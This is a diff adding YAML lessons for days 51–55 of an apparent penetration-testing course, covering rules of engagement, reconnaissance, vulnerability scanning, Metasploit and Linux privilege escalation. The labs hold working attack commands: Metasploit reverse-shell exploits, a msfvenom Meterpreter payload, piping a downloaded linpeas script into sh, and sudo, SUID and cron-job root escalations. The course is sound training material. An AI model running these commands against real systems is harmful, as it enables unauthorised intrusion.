@@ -1,0 +1,506 @@
+- day: 51
+  title: Penetration Testing Methodology and Rules of Engagement
+  hook: Welcome to Phase 5. Hacking without a method is just noise — and without permission it’s a crime. Learn how professional penetration tests are scoped, run and reported.
+  level: Intermediate
+  time: 75 min
+  lab: Documents and your lab
+  goals:
+    - Explain the phases of a penetration test
+    - Compare black-box, grey-box and white-box testing
+    - Write a scope and rules of engagement document
+    - Distinguish pentests, vulnerability scans, red teams and bug bounties
+    - Set up an organised workspace for an engagement
+  why:
+    - Legal protection | A signed authorisation is the difference between a pentester and a criminal.
+    - Clients pay for method | Repeatable, well-documented testing is what clients and auditors trust.
+    - Career entry | Junior pentesters are judged on discipline and reporting as much as hacking.
+  concepts:
+    - type: steps
+      eyebrow: Phases
+      title: The phases of a penetration test
+      steps:
+        - Pre-engagement | Scope, rules, contacts and legal authorisation
+        - Recon | Passive and active information gathering (Day 52)
+        - Scanning | Find services and vulnerabilities (Days 24 and 53)
+        - Exploitation | Prove impact safely (Day 54)
+        - Post-exploitation | Privilege escalation and lateral movement (Days 55–58)
+        - Reporting | Findings, risk and fixes (Day 59)
+    - type: table
+      eyebrow: Engagement types
+      title: Which assessment is which
+      head: [Type, Goal, Typical length]
+      widths: [3.0, 6.2, 2.93]
+      rows:
+        - Vulnerability scan | Automated list of known issues | Hours
+        - Penetration test | Find and prove exploitable weaknesses in scope | 1–3 weeks
+        - Red team | Emulate a real adversary and test detection and response | Weeks to months
+        - Purple team | Red and blue work together to improve detections | Days to weeks
+        - Bug bounty | Crowd-sourced testing under public rules, paid per valid bug | Continuous
+    - type: cards
+      eyebrow: Rules of engagement
+      title: What the RoE document must cover
+      cards:
+        - Scope | Exact IPs, domains, apps and cloud accounts — and what is out of scope.
+        - Time window | Dates and hours testing is allowed.
+        - Allowed techniques | Is phishing, DoS or social engineering permitted?
+        - Data handling | How evidence and any sensitive data are stored and destroyed.
+        - Contacts | Emergency contacts on both sides and a stop-work procedure.
+        - Authorisation | Signed by someone with the authority to approve testing.
+    - type: compare
+      eyebrow: Knowledge levels
+      title: Black, grey and white box
+      labels: [Less information, More information]
+      left:
+        - Black box — tester starts with nothing, like an outsider
+        - Realistic for external attackers
+        - Slower; may miss deep issues
+        - Spends budget on recon
+      right:
+        - Grey box — some credentials or docs
+        - White box — source code, architecture and admin access
+        - Finds more bugs per day of testing
+        - Best value for most internal assessments
+  labs:
+    - title: Set up an engagement workspace
+      goal: Organisation is half of good pentesting.
+      code: |
+        ENG=acme-2027-int
+        mkdir -p ~/engagements/$ENG/{scope,recon,scans,exploits,loot,screenshots,report}
+        echo "10.10.10.0/24" > ~/engagements/$ENG/scope/in-scope.txt
+        echo "10.10.10.1" > ~/engagements/$ENG/scope/out-of-scope.txt
+        # Log every command you run, with timestamps
+        script -a -t 2>~/engagements/$ENG/terminal.timing ~/engagements/$ENG/terminal.log
+    - title: Enforce scope in your tools
+      goal: Never touch an out-of-scope host by accident.
+      code: |
+        nmap -sn -iL scope/in-scope.txt --excludefile scope/out-of-scope.txt -oA recon/hosts
+        # Python scope check before any tool run
+        python3 -c "import ipaddress,sys; s=ipaddress.ip_network('10.10.10.0/24'); print(ipaddress.ip_address(sys.argv[1]) in s)" 10.10.10.7
+        > True
+  do:
+    - Get written, signed authorisation before anything else
+    - Log every command with timestamps
+    - Stop and call the client if you find something critical
+    - Protect client data as if it were your own
+  avoid:
+    - Testing anything not explicitly in scope
+    - Running destructive exploits without approval
+    - Keeping client data after the engagement
+    - Bragging about client findings online
+  cheat:
+    - script -a FILE ~~ Record your terminal session
+    - nmap -iL in.txt --excludefile out.txt ~~ Scan only what’s in scope
+    - PTES / OWASP WSTG / NIST SP 800-115 ~~ Testing methodologies to follow
+    - Rules of engagement ~~ Scope, window, techniques, contacts, authorisation
+  quiz:
+    - What makes penetration testing legal? | Explicit written authorisation from someone with authority over the systems, within an agreed scope.
+    - How does a red team differ from a pentest? | A red team emulates a real adversary to test detection and response; a pentest finds as many exploitable weaknesses as possible in scope.
+    - What should you do if you find evidence of a real breach during a test? | Stop and immediately contact the client’s emergency contact per the rules of engagement.
+  challenge: Write a complete rules-of-engagement document for an internal pentest of your home lab, signed by you as the client.
+  deliver: The RoE in days/day-051 — reuse it as a template for future work.
+
+- day: 52
+  title: Reconnaissance and OSINT
+  hook: The more you know before you attack, the less noise you make. Learn passive and active recon — subdomains, people, tech stacks and leaked secrets — using open sources.
+  level: Intermediate
+  time: 120 min
+  lab: Kali and public sources (only your own or authorised targets)
+  goals:
+    - Distinguish passive from active reconnaissance
+    - Enumerate subdomains with certificate logs and DNS tools
+    - Fingerprint technologies and exposed services
+    - Find leaked secrets and exposed documents
+    - Collect people and organisation information ethically
+  why:
+    - Attackers start here | Threat actors map employees, domains and exposed services long before they strike.
+    - Attack surface management | Companies use the same techniques to find forgotten assets.
+    - Bug bounty edge | Hunters who find the forgotten subdomain find the bugs.
+  concepts:
+    - type: compare
+      eyebrow: Approach
+      title: Passive versus active recon
+      labels: [Passive — no contact with the target, Active — touches the target]
+      left:
+        - Certificate Transparency logs
+        - Search engines and dorks
+        - WHOIS and historical DNS
+        - Shodan, Censys, public code and breach data
+      right:
+        - DNS brute forcing against their servers
+        - Port and service scanning
+        - Web crawling and content discovery
+        - Requires authorisation and scope
+    - type: cards
+      eyebrow: Sources
+      title: High-value OSINT sources
+      cards:
+        - crt.sh | Subdomains from Certificate Transparency.
+        - Shodan and Censys | Internet-wide scans of exposed services and versions.
+        - GitHub and GitLab | Leaked keys, internal hostnames and configs in public repos.
+        - "Search engines | site:, filetype: and inurl: dorks find exposed files."
+        - Wayback Machine | Old pages, endpoints and parameters.
+        - LinkedIn and job ads | Staff names, email format and tech stack.
+    - type: steps
+      eyebrow: Workflow
+      title: An external recon workflow
+      steps:
+        - Root domains | WHOIS, ASN and acquisitions
+        - Subdomains | CT logs, passive DNS, brute force
+        - Live hosts | Resolve and probe HTTP
+        - Fingerprint | Tech stack, screenshots, WAF
+        - Prioritise | Login pages, admin panels, old versions
+  labs:
+    - title: Subdomain enumeration
+      goal: Use your own domain or a bug bounty programme that allows recon.
+      code: |
+        curl -s "https://crt.sh/?q=%25.example.com&output=json" | jq -r '.[].name_value' | sed 's/\*\.//' | sort -u > subs.txt
+        subfinder -d example.com -silent >> subs.txt
+        sort -u subs.txt -o subs.txt && wc -l subs.txt
+        # Which ones resolve and serve HTTP?
+        cat subs.txt | httpx -silent -title -tech-detect -status-code
+    - title: Fingerprint and search exposed services
+      goal: Learn what a target looks like from the internet.
+      code: |
+        whatweb -a 3 https://example.com
+        whois example.com | grep -iE "registrar|creation|name server"
+        # Shodan CLI (free account API key)
+        shodan host 93.184.215.14
+        shodan search 'ssl.cert.subject.cn:"example.com"' --fields ip_str,port,product
+    - title: Hunt leaked secrets in public code
+      goal: Scan your own public repos — or a target in scope — for committed secrets.
+      code: |
+        # Scan a repository’s full history
+        docker run --rm -v "$PWD:/repo" zricethezav/gitleaks detect -s /repo -v
+        trufflehog github --org=your-org --only-verified
+        # Search-engine dorks (run in a browser)
+        | site:example.com filetype:pdf   site:github.com "example.com" password
+  do:
+    - Start passive, then go active only within scope
+    - Record every source and time for your report
+    - Scan your own organisation’s exposure regularly
+    - Verify findings before reporting them
+  avoid:
+    - Active recon on targets you are not authorised to test
+    - Collecting personal data you don’t need
+    - Using leaked credentials to log in
+    - Trusting one source without verification
+  cheat:
+    - crt.sh/?q=%25.DOMAIN ~~ Subdomains from certificate logs
+    - subfinder -d DOMAIN ~~ Passive subdomain discovery
+    - httpx -title -tech-detect ~~ Probe and fingerprint web hosts
+    - whatweb URL ~~ Identify web technologies
+    - shodan host IP ~~ Exposed services on an IP
+    - gitleaks detect / trufflehog ~~ Find secrets in code
+  quiz:
+    - Is querying crt.sh active or passive recon? | Passive — it queries a public log, not the target.
+    - Why are job adverts useful for recon? | They reveal technologies, tools and team structures the company uses.
+    - What should you do if you find valid leaked credentials during recon? | Report them to the client; never use them without explicit authorisation.
+  challenge: Run full passive recon on your own domain or an authorised bug bounty target and build an asset inventory.
+  deliver: An attack-surface report — subdomains, technologies, exposed services and top risks — in days/day-052.
+
+- day: 53
+  title: Vulnerability Scanning and Management
+  hook: Thousands of new CVEs appear every year — nobody can patch them all. Learn to scan, read CVSS and EPSS, use CISA KEV, and prioritise what actually gets exploited.
+  level: Intermediate
+  time: 120 min
+  lab: Greenbone/OpenVAS and Nuclei against Metasploitable
+  goals:
+    - Explain the vulnerability management lifecycle
+    - Run authenticated and unauthenticated scans
+    - Read CVE, CVSS, EPSS and CISA KEV data
+    - Prioritise findings by real-world risk
+    - Track remediation with SLAs and re-scans
+  why:
+    - Exploitation is fast | Attackers often exploit newly disclosed edge-device bugs within days.
+    - Volume is overwhelming | Tens of thousands of CVEs are published each year — prioritisation is the job.
+    - Auditors check it | Every framework requires a working vulnerability management process.
+  concepts:
+    - type: steps
+      eyebrow: Lifecycle
+      title: The vulnerability management lifecycle
+      steps:
+        - Discover | Asset inventory — you can’t scan what you don’t know
+        - Scan | Network, agent, container and cloud scanners
+        - Prioritise | CVSS, EPSS, KEV, asset value and exposure
+        - Remediate | Patch, configure or mitigate within SLA
+        - Verify | Re-scan and report trends
+    - type: table
+      eyebrow: Scoring
+      title: The signals that drive prioritisation
+      head: [Signal, What it tells you, Use it for]
+      widths: [2.4, 5.3, 4.43]
+      rows:
+        - CVE | Unique ID for a public vulnerability | Tracking and lookup
+        - CVSS 4.0 | Technical severity, 0–10 | Baseline severity
+        - EPSS | Probability of exploitation in the next 30 days | Likelihood
+        - CISA KEV | Known to be exploited in the wild | Patch now
+        - Asset context | Internet-facing? Crown jewel? | Business impact
+        - SSVC | Decision tree — act, attend, track | Consistent triage
+    - type: compare
+      eyebrow: Scan types
+      title: Unauthenticated versus authenticated scans
+      labels: [Unauthenticated, Authenticated]
+      left:
+        - Sees what an outside attacker sees
+        - Banner and version guessing
+        - More false positives and negatives
+        - Good for external perimeter checks
+      right:
+        - Logs in and reads installed packages
+        - Accurate patch-level findings
+        - Finds local misconfigurations
+        - Needs managed scan credentials
+  labs:
+    - title: Scan with Greenbone (OpenVAS)
+      goal: Community containers — first start downloads feeds and takes a while.
+      code: |
+        curl -fsSL https://greenbone.github.io/docs/latest/_static/compose.yaml -o greenbone.yml
+        docker compose -f greenbone.yml -p greenbone up -d
+        # Web UI on https://127.0.0.1:9392 — create a target for 10.10.10.5 and a Full and fast task
+        docker compose -f greenbone.yml -p greenbone logs -f gvmd | grep -i "feed"
+    - title: Fast template scanning with Nuclei
+      goal: Nuclei runs community templates for known CVEs and misconfigurations.
+      code: |
+        nuclei -update-templates
+        nuclei -u http://10.10.10.5 -severity critical,high -o nuclei-high.txt
+        nuclei -u http://10.10.10.5 -tags cve,kev -stats
+    - title: Prioritise with EPSS and KEV
+      goal: Turn a list of CVEs into a ranked patch list.
+      code: |
+        CVE=CVE-2024-3400
+        curl -s "https://api.first.org/data/v1/epss?cve=$CVE" | jq '.data[0] | {cve, epss, percentile}'
+        curl -s https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json | jq --arg c $CVE '.vulnerabilities[] | select(.cveID==$c) | {cveID, vendorProject, dateAdded}'
+  do:
+    - Patch KEV and high-EPSS findings first
+    - Use authenticated scans for accuracy
+    - Set remediation SLAs by risk
+    - Re-scan to verify every fix
+  avoid:
+    - Sorting by CVSS alone
+    - Dumping raw scanner reports on other teams
+    - Scanning production with intrusive checks without approval
+    - Ignoring assets that aren’t in the inventory
+  cheat:
+    - nuclei -u URL -severity critical,high ~~ Template scan for serious issues
+    - nmap --script vulners -sV HOST ~~ Map versions to CVEs
+    - api.first.org/data/v1/epss?cve=ID ~~ EPSS score for a CVE
+    - CISA KEV JSON feed ~~ Known exploited vulnerabilities
+    - nvd.nist.gov / cve.org ~~ CVE details
+  quiz:
+    - What does EPSS estimate? | The probability that a CVE will be exploited in the wild in the next 30 days.
+    - Why prioritise CISA KEV entries? | They are confirmed to be exploited by real attackers.
+    - Why are authenticated scans more accurate? | They read installed package versions and configs directly instead of guessing from banners.
+  challenge: Scan Metasploitable with two tools, merge the findings and produce a top-10 remediation list ranked by KEV, EPSS and exposure.
+  deliver: The ranked list with justification in days/day-053.
+
+- day: 54
+  title: Exploitation with Metasploit
+  hook: Metasploit turns a known vulnerability into a working exploit in minutes. Learn its workflow, payloads and Meterpreter — and how defenders spot it.
+  level: Intermediate
+  time: 120 min
+  lab: Kali and Metasploitable 2 (isolated)
+  goals:
+    - Navigate msfconsole — search, use, set, run
+    - Choose between exploits, payloads and auxiliary modules
+    - Understand bind versus reverse shells and staged payloads
+    - Exploit known vulnerable services on Metasploitable
+    - Use Meterpreter for basic post-exploitation
+  why:
+    - Industry standard | Metasploit is used in pentests, red teams and exploit validation worldwide.
+    - Proves real risk | A working exploit convinces stakeholders far more than a scan line.
+    - Know the signatures | Defenders see Meterpreter and msfvenom payloads regularly in alerts.
+  concepts:
+    - type: cards
+      eyebrow: Building blocks
+      title: Metasploit module types
+      cards:
+        - Exploit | Code that triggers a vulnerability.
+        - Payload | What runs after exploitation — shell or Meterpreter.
+        - Auxiliary | Scanners, fuzzers and brute forcers — no payload.
+        - Post | Actions after access — gather data, escalate.
+        - Encoder and evasion | Change payload appearance (rarely beats modern EDR).
+        - msfvenom | Build standalone payloads in many formats.
+    - type: compare
+      eyebrow: Shells
+      title: Bind versus reverse shells
+      labels: [Bind shell, Reverse shell]
+      left:
+        - Target opens a port and waits
+        - Attacker connects in
+        - Blocked by most inbound firewalls
+        - Rare in real attacks
+      right:
+        - Target connects out to the attacker
+        - Passes most outbound firewall rules
+        - The default for real-world attacks
+        - Detect via unusual outbound connections
+    - type: steps
+      eyebrow: Workflow
+      title: The msfconsole workflow
+      steps:
+        - search | Find a module by CVE, name or service
+        - use | Select it and read info
+        - set | RHOSTS, LHOST, payload and options
+        - check | Test if the target is vulnerable, where supported
+        - run | Exploit and get a session
+  labs:
+    - title: Exploit the vsftpd 2.3.4 backdoor
+      goal: A famous backdoored FTP version on Metasploitable.
+      code: |
+        msfconsole -q
+        | msf6 > search vsftpd
+        | msf6 > use exploit/unix/ftp/vsftpd_234_backdoor
+        | msf6 > set RHOSTS 10.10.10.5
+        | msf6 > run
+        > [*] Command shell session 1 opened (10.10.10.4:39121 -> 10.10.10.5:6200)
+        | id
+        > uid=0(root) gid=0(root)
+    - title: Samba usermap_script with a reverse shell
+      goal: Practise setting LHOST and choosing a payload.
+      code: |
+        | msf6 > use exploit/multi/samba/usermap_script
+        | msf6 > set RHOSTS 10.10.10.5
+        | msf6 > set LHOST 10.10.10.4
+        | msf6 > set payload cmd/unix/reverse_netcat
+        | msf6 > run
+        | msf6 > sessions -l
+    - title: Meterpreter and msfvenom basics
+      goal: Build a lab payload and handle its connection.
+      code: |
+        msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=10.10.10.4 LPORT=4444 -f elf -o lab-payload.elf
+        | msf6 > use exploit/multi/handler
+        | msf6 > set payload linux/x64/meterpreter/reverse_tcp
+        | msf6 > set LHOST 10.10.10.4
+        | msf6 > run -j
+        | meterpreter > sysinfo
+        | meterpreter > getuid
+  do:
+    - Use check before run where available
+    - Prefer non-destructive modules in client environments
+    - Log sessions and clean up payloads afterwards
+    - Understand what an exploit does before running it
+  avoid:
+    - Running exploits outside scope
+    - Leaving payloads or backdoors on client systems
+    - Using public exploit code you haven’t read
+    - Assuming one failed exploit means a system is safe
+  cheat:
+    - msfconsole -q ~~ Start Metasploit quietly
+    - search cve:2024 type:exploit ~~ Find modules
+    - use / info / show options ~~ Select and inspect a module
+    - set RHOSTS IP / set LHOST IP ~~ Target and callback address
+    - sessions -l / sessions -i N ~~ List and interact with sessions
+    - msfvenom -p PAYLOAD -f FORMAT ~~ Build a standalone payload
+  quiz:
+    - Why are reverse shells more common than bind shells? | Outbound connections usually pass firewalls that block inbound ones.
+    - What is the difference between an exploit and a payload? | The exploit triggers the vulnerability; the payload is the code that runs afterwards.
+    - What does LHOST mean? | The attacker’s listening IP address that the payload connects back to.
+  challenge: Exploit three different Metasploitable services with three different modules and note the detection evidence each leaves on the victim.
+  deliver: An exploitation log with screenshots and detection notes in days/day-054.
+
+- day: 55
+  title: Linux Privilege Escalation
+  hook: You have a shell as www-data — now what? Learn the systematic checks that turn a low-privilege foothold into root, and the hardening that stops each one.
+  level: Intermediate
+  time: 120 min
+  lab: TryHackMe Linux PrivEsc room or your own vulnerable VM
+  goals:
+    - Run a structured Linux enumeration
+    - Exploit sudo misconfigurations with GTFOBins
+    - Abuse SUID binaries and Linux capabilities
+    - Exploit writable cron jobs, scripts and PATH issues
+    - Know when kernel exploits apply — and their risks
+  why:
+    - Every foothold needs it | Initial access usually lands as a low-privilege user.
+    - Misconfigurations dominate | Most real privilege escalations come from bad sudo rules, SUID files and writable scripts.
+    - Defenders fix the same list | The attacker’s checklist is the hardening checklist.
+  concepts:
+    - type: table
+      eyebrow: Checklist
+      title: The Linux privilege escalation checklist
+      head: [Check, Command, What to look for]
+      widths: [2.6, 4.6, 4.93]
+      rows:
+        - sudo rights | sudo -l | NOPASSWD entries, editors, interpreters
+        - SUID files | find / -perm -4000 2>/dev/null | Unusual binaries listed on GTFOBins
+        - Capabilities | getcap -r / 2>/dev/null | cap_setuid on python or perl
+        - Cron jobs | cat /etc/crontab; ls /etc/cron.* | Root jobs running writable scripts
+        - Writable files | find / -writable -type f 2>/dev/null | Scripts and configs run by root
+        - Kernel | uname -a | Old kernels with public exploits
+        - Credentials | grep -ri password /etc /home 2>/dev/null | Reused passwords in configs and history
+    - type: cards
+      eyebrow: Techniques
+      title: Common escalation paths
+      cards:
+        - Sudo abuse | sudo vim, less, find or python can spawn a root shell.
+        - SUID binaries | A SUID find or cp lets you read or write as root.
+        - Capabilities | python with cap_setuid can call setuid(0).
+        - Cron and scripts | Root runs a script you can edit — add your command.
+        - PATH hijacking | A root script calls tar without a full path.
+        - Docker group | Members can mount the host filesystem — effectively root.
+    - type: compare
+      eyebrow: Defense
+      title: Closing the doors
+      labels: [Harden, Detect]
+      left:
+        - Minimal sudo rules with full paths, no shells or editors
+        - Remove unnecessary SUID bits and capabilities
+        - Root-owned scripts and cron jobs not writable by others
+        - Patch the kernel and remove compilers on servers
+      right:
+        - Auditd rules on setuid and sudo use
+        - Alert when shells spawn from sudo’d editors
+        - File integrity monitoring on cron and scripts
+        - EDR rules for known privesc tools like LinPEAS
+  labs:
+    - title: Automated enumeration
+      goal: LinPEAS highlights likely escalation paths in colour.
+      code: |
+        # On Kali — serve the script
+        wget https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh
+        python3 -m http.server 8000
+        # On the target shell
+        curl -s http://10.10.10.4:8000/linpeas.sh | sh | tee /tmp/lp.txt
+    - title: Sudo and SUID abuse with GTFOBins
+      goal: Check gtfobins.github.io for every binary you find.
+      code: |
+        sudo -l
+        > (root) NOPASSWD: /usr/bin/find
+        sudo find . -exec /bin/sh \; -quit
+        # SUID python — keep privileges with -p
+        find / -perm -4000 -name "python*" 2>/dev/null
+        /usr/bin/python3 -c 'import os; os.execl("/bin/sh", "sh", "-p")'
+        id
+        > uid=33(www-data) euid=0(root)
+    - title: Writable cron script
+      goal: Root runs /opt/backup.sh every minute — and you can write to it.
+      code: |
+        cat /etc/crontab
+        > * * * * * root /opt/backup.sh
+        ls -l /opt/backup.sh
+        > -rwxrwxrwx 1 root root 45 /opt/backup.sh
+        echo 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash' >> /opt/backup.sh
+        sleep 60; /tmp/rootbash -p
+  do:
+    - Enumerate methodically before exploiting
+    - Check GTFOBins for every unusual binary
+    - Prefer config abuse over kernel exploits — less crash risk
+    - Write down the root cause for the report
+  avoid:
+    - Running kernel exploits on production without approval
+    - Leaving rootbash or SUID copies behind
+    - Skipping manual checks because LinPEAS found nothing
+    - Making permanent changes on client systems
+  cheat:
+    - sudo -l ~~ What can I run as root?
+    - find / -perm -4000 2>/dev/null ~~ SUID files
+    - getcap -r / 2>/dev/null ~~ Files with capabilities
+    - cat /etc/crontab; ls -la /etc/cron.* ~~ Scheduled root jobs
+    - linpeas.sh ~~ Automated privesc enumeration
+    - gtfobins.github.io ~~ Shell escapes for Unix binaries
+  quiz:
+    - Why is sudo access to vim dangerous? | vim can run shell commands, so it spawns a root shell.
+    - What does the -p flag do for bash with SUID set? | It keeps the elevated effective user ID instead of dropping it.
+    - Why is membership of the docker group equivalent to root? | Members can start a container that mounts the host filesystem with root privileges.
+  challenge: Complete a Linux privesc room on TryHackMe or Hack The Box and document three different escalation paths with their fixes.
+  deliver: A privesc write-up with root causes and hardening fixes in days/day-055.
